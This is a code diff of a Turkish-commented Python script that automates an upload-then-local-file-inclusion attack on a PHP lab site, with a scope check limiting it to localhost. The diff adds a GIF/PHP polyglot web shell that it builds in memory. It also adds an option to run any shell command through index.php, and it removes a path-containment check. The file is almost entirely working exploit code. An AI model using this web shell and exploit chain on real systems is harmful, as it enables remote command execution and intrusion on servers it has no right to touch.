@@ -6,110 +6,124 @@ import re
 import sys
 from pathlib import Path
 from urllib.parse import urlparse
+import io
 
 import requests
 
-PROJECT = Path(__file__).resolve().parent
-PAYLOAD = PROJECT / "uploads" / "avatar.gif"
-
-
 def main():
-
-    parser = argparse.ArgumentParser()
-    parser.add_argument("--target", required=True)
+    # 1. Argüman Desteği
+    parser = argparse.ArgumentParser(description="LFI/RCE Laboratuvar Otomasyon Betiği")
+    parser.add_argument("--target", required=True, help="Hedef URL (örn: http://127.0.0.1/zehirli)")
+    parser.add_argument("--cmd", default="whoami", help="Çalıştırılacak sistem komutu")
     args = parser.parse_args()
 
     target = args.target.rstrip("/")
     parsed = urlparse(target)
 
-    # Yalnızca yerel Kali laboratuvarı
-    if parsed.scheme != "http" or parsed.hostname not in (
-        "127.0.0.1", "localhost"
-    ):
-        sys.exit("Hata: Yalnızca yerel laboratuvar kullanılabilir.")
+    # 2. Güvenlik / Kapsam Kontrolü
+    if parsed.scheme != "http" or parsed.hostname not in ("127.0.0.1", "localhost"):
+        sys.exit("Hata: Yalnızca yerel laboratuvar (127.0.0.1/localhost) kullanılabilir.")
 
-    if not PAYLOAD.is_file():
-        sys.exit("Hata: uploads/avatar.gif bulunamadı.")
+    if not parsed.path and parsed.path != "/":
+        # Kök dizindeysek veya alt dizindeyse path'ı koru, ama temel URL'yi temizle
+        base_url = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
+    else:
+        base_url = target
 
+    print(f"[1] Hedef: {base_url}")
+    print(f"[1] Komut: {args.cmd}")
+
+    # 3. Otomatik Payload Üretimi (Bellekten)
+    # GIF89a magic byte'ları ve PHP kodu içeren polyglot payload
+    php_code = '<?php system($_GET["cmd"]); ?>'
+    # GIF başlığı ve dolgu (padding) ekleyerek geçerli bir GIF görünümü ver
+    gif_header = b"GIF89a"
+    # PHP kodunu bytes'a çevir ve gerekirse null byte ile temizle
+    payload_bytes = php_code.encode('utf-8')
+    
+    # Basit bir poliglot yapısı: Header + PHP Code + Trailing GIF data
+    # Birçok LFI bağlamında bu yeterli olur
+    full_payload = gif_header + payload_bytes + b"\x00" * 16 # 16 null byte padding
+
+    # 4. Otomatik Yükleme (POST)
+    print("[2] Polyglot payload oluşturuldu ve yükleniyor...")
+    
     session = requests.Session()
-    session.trust_env = False
+    session.trust_env = False # Proxy env değişkenlerini yok say
+    
+    # Dosya içeriğini io.BytesIO olarak sarmala
+    payload_file = io.BytesIO(full_payload)
+    payload_file.name = "avatar.gif"
 
-    print("[1] Hedef:", target)
-    print("[2] avatar.gif yükleniyor...")
-
-    with PAYLOAD.open("rb") as gif:
+    try:
         response = session.post(
-            target + "/upload.php",
+            base_url + "/upload.php",
             files={
                 "avatar": (
                     "avatar.gif",
-                    gif,
+                    payload_file,
                     "image/gif"
                 )
             },
             timeout=15
         )
+    except requests.RequestException as e:
+        sys.exit(f"Bağlantı hatası (Upload): {e}")
 
-    print("[+] Upload HTTP:", response.status_code)
+    print(f"[+] Upload HTTP: {response.status_code}")
 
     if not response.ok:
-        sys.exit("Dosya yükleme başarısız.")
+        sys.exit("Dosya yükleme başarısız oldu.")
 
-    match = re.search(
-        r"Başarıyla yüklendi:\s*(uploads/[^\s<]+)",
-        response.text
-    )
-
+    # Yanıttan dosya yolunu regex ile çek
+    # Örnek yanıt: "Başarıyla yüklendi: uploads/avatar_abc123.gif"
+    match = re.search(r"Başarıyla yüklendi:\s*(uploads/[^\s<\"']+)", response.text)
+    
     if not match:
-        sys.exit("Dosya yolu alınamadı: " + response.text[:300])
+        sys.exit("Dosya yolu alınamadı. Ham yanıt:\n" + response.text[:500])
 
     uploaded_path = match.group(1)
-    print("[+] Dosya yolu:", uploaded_path)
+    print(f"[+] Yüklenen Dosya Yolu: {uploaded_path}")
 
-    include_path = (PROJECT / uploaded_path).resolve()
+    # 5. Otomatik Tetikleme ve Çıktı Ayrıştırma (GET)
+    # LFI/RCE tetikleme
+    print("[3] LFI/RCE tetikleniyor...")
+    
+    # page parametresine göreli yol verildiğinde sunucunun bunu nasıl çözdüğüne göre
+    # genellikle uploads/... yeterli olur. Eğer sunucu kökten referans veriyorsa
+    # bu yoldan devam edilir.
+    trigger_url = f"{base_url}/index.php"
+    params = {
+        "page": uploaded_path,
+        "cmd": args.cmd
+    }
 
-    if PROJECT.resolve() not in include_path.parents:
-        sys.exit("Geçersiz dosya yolu.")
+    try:
+        result = session.get(trigger_url, params=params, timeout=15)
+    except requests.RequestException as e:
+        sys.exit(f"Bağlantı hatası (Trigger): {e}")
 
-    if not include_path.is_file():
-        sys.exit("Yüklenen dosya bulunamadı.")
+    print(f"[+] LFI HTTP: {result.status_code}")
 
-    print("[3] LFI ve sabit whoami kanıtı kontrol ediliyor...")
-
-    result = session.get(
-        target + "/index.php",
-        params={
-            "page": str(include_path),
-            "cmd": "whoami"
-        },
-        timeout=15
-    )
-
-    print("[+] LFI HTTP:", result.status_code)
-
-    # PHP tarafından oluşturulan pre bloğunu bul
-    matches = re.findall(
-        r"<pre>(.*?)</pre>",
-        result.text,
-        re.IGNORECASE | re.DOTALL
-    )
-
+    # <pre> bloğunu bul ve temizle
+    matches = re.findall(r"<pre[^>]*>(.*?)</pre>", result.text, re.IGNORECASE | re.DOTALL)
+    
     if matches:
+        # Son <pre> bloğu genellikle en alakalı çıktıdır
         output = html.unescape(matches[-1]).strip()
-
+        
         if output:
-            print("\n[+] WHOAMI SONUCU:")
+            print("\n[+] KOMUT ÇIKTISI:")
+            print("-" * 40)
             print(output)
+            print("-" * 40)
             print("\n[+] Laboratuvar kontrolü tamamlandı.")
             return
 
-    print("[-] WHOAMI çıktısı bulunamadı.")
-    print("[-] Ham yanıt:")
+    # Hata durumu
+    print("[-] Komut çıktısı <pre> bloğunda bulunamadı.")
+    print("[-] Ham yanıt (ilk 500 karakter):")
     print(result.text[:500])
 
-
 if __name__ == "__main__":
-    try:
-        main()
-    except requests.RequestException as error:
-        sys.exit("HTTP hatası: " + str(error))
+    main()
